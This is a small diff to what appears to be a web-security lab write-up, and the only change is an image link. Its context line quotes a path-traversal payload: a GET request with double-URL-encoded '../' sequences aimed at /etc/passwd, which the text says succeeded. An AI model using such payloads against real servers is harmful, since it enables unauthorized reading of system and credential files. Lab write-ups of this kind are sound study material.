@@ -19,4 +19,4 @@ GET /image?filename=%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd 
 ```
 
 Targetting different parental paths one by one, the last payload succeeded. 
-![successful payload](1.png)
+![successful payload](images/1.png)
